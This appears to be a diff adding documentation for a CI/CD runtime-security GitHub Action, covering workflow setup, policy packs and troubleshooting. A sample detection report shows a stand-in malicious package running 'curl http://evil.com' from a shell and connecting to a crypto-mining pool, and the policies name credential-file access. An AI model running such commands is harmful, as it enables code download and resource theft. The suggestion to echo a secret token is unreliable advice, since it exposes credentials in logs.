@@ -1,0 +1,496 @@
+---
+title: 'GitHub Actions'
+description: 'Protect your CI/CD pipelines with Garnet'
+icon: 'github'
+---
+
+## Overview
+
+Integrate Garnet into your GitHub Actions workflows to detect and block malicious behavior during builds, tests, and deployments.
+
+**What you'll protect against**:
+- Malicious npm/pip/gem packages
+- Credential exfiltration
+- Workflow file tampering
+- Supply chain attacks
+
+## Quick Start
+
+### 1. Get Your API Token
+
+Sign up at [app.garnet.ai](https://app.garnet.ai) and copy your API token.
+
+### 2. Add Token to Repository Secrets
+
+Go to your repository → **Settings** → **Secrets and variables** → **Actions**
+
+Create a new secret:
+- **Name**: `GARNET_TOKEN`
+- **Value**: Your API token
+
+### 3. Add Garnet to Your Workflow
+
+<CodeGroup>
+
+```yaml Basic (npm project)
+name: Build with Garnet Protection
+on: [push, pull_request]
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: garnet-labs/garnet-action@v1
+        with:
+          token: ${{ secrets.GARNET_TOKEN }}
+
+      - name: Install dependencies
+        run: npm install
+
+      - name: Run tests
+        run: npm test
+
+      - name: Build
+        run: npm run build
+```
+
+```yaml Advanced (with policy pack)
+name: Build with Custom Policies
+on: [push, pull_request]
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: garnet-labs/garnet-action@v1
+        with:
+          token: ${{ secrets.GARNET_TOKEN }}
+          policy_pack: ci-strict
+          fail_on_block: true
+          report_pr: true
+
+      - name: Install dependencies
+        run: npm ci
+
+      - name: Run tests
+        run: npm test
+```
+
+```yaml Multi-language project
+name: Multi-language Build
+on: [push]
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: garnet-labs/garnet-action@v1
+        with:
+          token: ${{ secrets.GARNET_TOKEN }}
+          policy_pack: ci-polyglot
+
+      - name: Setup Node
+        uses: actions/setup-node@v4
+
+      - name: Setup Python
+        uses: actions/setup-python@v5
+
+      - name: Install all dependencies
+        run: |
+          npm install
+          pip install -r requirements.txt
+
+      - name: Run all tests
+        run: |
+          npm test
+          pytest
+```
+
+</CodeGroup>
+
+## Configuration Options
+
+### Action Inputs
+
+| Input | Description | Default | Required |
+|-------|-------------|---------|----------|
+| `token` | Garnet API token | - | ✅ |
+| `policy_pack` | Policy pack to use | `ci-default` | ❌ |
+| `fail_on_block` | Fail workflow if threats blocked | `true` | ❌ |
+| `report_pr` | Comment on PR with detection summary | `false` | ❌ |
+| `scope` | Scope for detections | `workflow` | ❌ |
+| `cloud_url` | Garnet Cloud endpoint | `https://api.garnet.ai` | ❌ |
+
+### Policy Packs for CI/CD
+
+<Tabs>
+  <Tab title="ci-default">
+    **Best for**: Initial rollout, testing Garnet
+
+    **Mode**: Monitor only
+
+    **Policies**:
+    - Log all network connections
+    - Monitor shell spawns
+    - Track file modifications
+  </Tab>
+
+  <Tab title="ci-strict">
+    **Best for**: Production workflows
+
+    **Mode**: Enforce + block
+
+    **Policies**:
+    - Block unexpected shell spawns
+    - Block connections to known C2 domains
+    - Block credential file access
+    - Block workflow file modifications
+  </Tab>
+
+  <Tab title="ci-polyglot">
+    **Best for**: Multi-language projects
+
+    **Mode**: Enforce
+
+    **Policies**:
+    - npm/yarn postinstall script restrictions
+    - pip setup.py execution limits
+    - gem install hooks monitoring
+    - go module download safety
+  </Tab>
+</Tabs>
+
+## Example Workflows
+
+### Detect Malicious npm Package
+
+This workflow will **block** if an npm package attempts unexpected behavior:
+
+```yaml
+name: Secure npm install
+on: [pull_request]
+
+jobs:
+  security-check:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: garnet-labs/garnet-action@v1
+        with:
+          token: ${{ secrets.GARNET_TOKEN }}
+          policy_pack: ci-strict
+          fail_on_block: true
+          report_pr: true
+
+      - name: Install dependencies
+        run: npm ci
+
+      # If a malicious package tries to:
+      # - Spawn a shell → BLOCKED
+      # - Make network requests → BLOCKED
+      # - Access /home/runner/.ssh → BLOCKED
+      # Workflow will FAIL and PR will show detection details
+```
+
+### Monitor-Only Mode (Safe Rollout)
+
+Start in monitor mode to build baseline without blocking:
+
+```yaml
+name: Baseline Learning
+on: [push]
+
+jobs:
+  monitor:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: garnet-labs/garnet-action@v1
+        with:
+          token: ${{ secrets.GARNET_TOKEN }}
+          policy_pack: ci-default  # Monitor mode
+          fail_on_block: false
+
+      - run: npm install && npm test
+
+      # All activity is logged
+      # No blocking occurs
+      # Review detections in dashboard before enabling enforcement
+```
+
+After 5-10 runs, review the dashboard and switch to `ci-strict`.
+
+### PR Comment Reporting
+
+Get detection summaries posted directly to your pull requests:
+
+```yaml
+name: Build with PR Reports
+on: [pull_request]
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: garnet-labs/garnet-action@v1
+        with:
+          token: ${{ secrets.GARNET_TOKEN }}
+          report_pr: true  # Post summary to PR
+
+      - run: npm ci && npm test
+```
+
+**Example PR Comment**:
+
+```markdown
+## 🛡️ Garnet Security Report
+
+**Status**: ✅ No threats detected
+
+**Activity Summary**:
+- 1,247 events monitored
+- 0 detections
+- 0 blocks
+
+**Details**: [View in dashboard](https://app.garnet.ai/workflows/abc123)
+
+---
+
+**Status**: 🚨 Threats blocked
+
+**Activity Summary**:
+- 2,103 events monitored
+- 2 detections
+- 2 blocks
+
+**Blocked Actions**:
+1. **Unexpected Shell Spawn**
+   - Package: `malicious-package@1.0.0`
+   - Process: `/usr/bin/node → /bin/sh -c curl http://evil.com`
+   - Policy: `InterpreterShellSpawn`
+
+2. **Known C2 Connection**
+   - Destination: `pool.xmrig.com:3333`
+   - Policy: `DropDomain`
+
+**Recommendation**: Remove `malicious-package` from dependencies.
+
+[View full incident →](https://app.garnet.ai/incidents/xyz789)
+```
+
+## Self-Hosted Runners
+
+Garnet works with self-hosted runners. Ensure:
+
+1. **Linux kernel 5.4+**
+   ```bash
+   uname -r
+   ```
+
+2. **Docker installed** (for containerized builds)
+
+3. **Privileged mode enabled** (if using Docker-in-Docker)
+
+```yaml
+jobs:
+  build:
+    runs-on: self-hosted
+    container:
+      image: ubuntu:22.04
+      options: --privileged  # Required for eBPF
+    steps:
+      - uses: garnet-labs/garnet-action@v1
+        with:
+          token: ${{ secrets.GARNET_TOKEN }}
+```
+
+## Matrix Builds
+
+Garnet works with matrix strategies:
+
+```yaml
+jobs:
+  test:
+    strategy:
+      matrix:
+        node: [16, 18, 20]
+        os: [ubuntu-latest, ubuntu-22.04]
+    runs-on: ${{ matrix.os }}
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: garnet-labs/garnet-action@v1
+        with:
+          token: ${{ secrets.GARNET_TOKEN }}
+
+      - uses: actions/setup-node@v4
+        with:
+          node-version: ${{ matrix.node }}
+
+      - run: npm ci && npm test
+```
+
+Each matrix job is monitored independently. Detections include matrix context.
+
+## Enterprise Features
+
+### Organization-Wide Policy
+
+Apply the same policy pack across all repositories:
+
+```yaml
+# .github/workflows/garnet.yml (in each repo)
+- uses: garnet-labs/garnet-action@v1
+  with:
+    token: ${{ secrets.GARNET_TOKEN }}
+    policy_pack: org-default  # Managed centrally
+```
+
+Update `org-default` in the Garnet dashboard to change all repos at once.
+
+### Workflow Allowlisting
+
+Only monitor specific workflows:
+
+```yaml
+- uses: garnet-labs/garnet-action@v1
+  if: contains(github.workflow, 'production')
+  with:
+    token: ${{ secrets.GARNET_TOKEN }}
+    policy_pack: ci-strict
+```
+
+### Custom Scopes
+
+Tag workflows with custom scopes for granular policies:
+
+```yaml
+- uses: garnet-labs/garnet-action@v1
+  with:
+    token: ${{ secrets.GARNET_TOKEN }}
+    scope: "repo:${{ github.repository }},branch:${{ github.ref_name }}"
+```
+
+Then create scope-specific policies:
+- `repo:org/frontend-app,branch:main` → strict enforcement
+- `repo:org/frontend-app,branch:dev` → monitor only
+
+## Performance Impact
+
+**Typical overhead**:
+- Setup time: **3-5 seconds**
+- Runtime overhead: **< 1% CPU**
+- Network: **~100 KB per workflow run**
+
+For large monorepos with 10K+ events per run, expect **5-10 seconds** additional build time.
+
+## Troubleshooting
+
+<AccordionGroup>
+  <Accordion title="Action fails with 'permission denied'">
+    **Cause**: eBPF requires elevated permissions
+
+    **Solution**: Ensure runner has kernel 5.4+ and Docker is not in rootless mode.
+
+    For self-hosted runners:
+    ```bash
+    sudo setcap cap_sys_admin,cap_bpf+eip /usr/bin/garnet
+    ```
+  </Accordion>
+
+  <Accordion title="No events appearing in dashboard">
+    **Check**:
+    1. Verify token: `echo ${{ secrets.GARNET_TOKEN }}`
+    2. Check workflow logs for connection errors
+    3. Ensure repository is not rate-limited (> 10K runs/day)
+
+    **Debug**:
+    ```yaml
+    - uses: garnet-labs/garnet-action@v1
+      with:
+        token: ${{ secrets.GARNET_TOKEN }}
+        debug: true  # Verbose logging
+    ```
+  </Accordion>
+
+  <Accordion title="Workflow blocked but shouldn't be">
+    **False positive handling**:
+
+    1. Review detection in dashboard
+    2. If legitimate, add exception:
+       ```yaml
+       - uses: garnet-labs/garnet-action@v1
+         with:
+           token: ${{ secrets.GARNET_TOKEN }}
+           policy_pack: ci-strict
+           exceptions: |
+             allow:process:/usr/bin/curl
+             allow:network:npm-registry.org
+       ```
+    3. Or switch to monitor mode temporarily:
+       ```yaml
+       fail_on_block: false
+       ```
+  </Accordion>
+
+  <Accordion title="High event volume slowing builds">
+    **Optimize**:
+    ```yaml
+    - uses: garnet-labs/garnet-action@v1
+      with:
+        token: ${{ secrets.GARNET_TOKEN }}
+        sampling_rate: 0.5  # Sample 50% of events
+        filter_namespaces: "node_modules,vendor"
+    ```
+
+    Or switch to targeted monitoring:
+    ```yaml
+    - uses: garnet-labs/garnet-action@v1
+      with:
+        token: ${{ secrets.GARNET_TOKEN }}
+        monitor_only: "npm install,pip install"
+    ```
+  </Accordion>
+</AccordionGroup>
+
+## Upgrade Guide
+
+### v1 to v2
+
+```diff
+- uses: garnet-labs/garnet-action@v1
++ uses: garnet-labs/garnet-action@v2
+  with:
+    token: ${{ secrets.GARNET_TOKEN }}
+-   api_endpoint: https://api.garnet.ai
++   cloud_url: https://api.garnet.ai
+```
+
+See [full changelog](https://github.com/garnet-labs/garnet-action/releases).
+
+## Next Steps
+
+<CardGroup cols={2}>
+  <Card title="Run a Fire Drill" icon="fire" href="/fire-drills/npm-worm-ci">
+    Test with a simulated npm worm attack
+  </Card>
+  <Card title="Configure Policies" icon="list-check" href="/guides/custom-policies">
+    Customize CI/CD detection rules
+  </Card>
+  <Card title="PR Integrations" icon="git-pull-request" href="/guides/slack-and-pr-integrations">
+    Set up automated PR checks and comments
+  </Card>
+  <Card title="Baseline Learning" icon="chart-line" href="/guides/building-baselines">
+    Reduce false positives with behavior learning
+  </Card>
+</CardGroup>
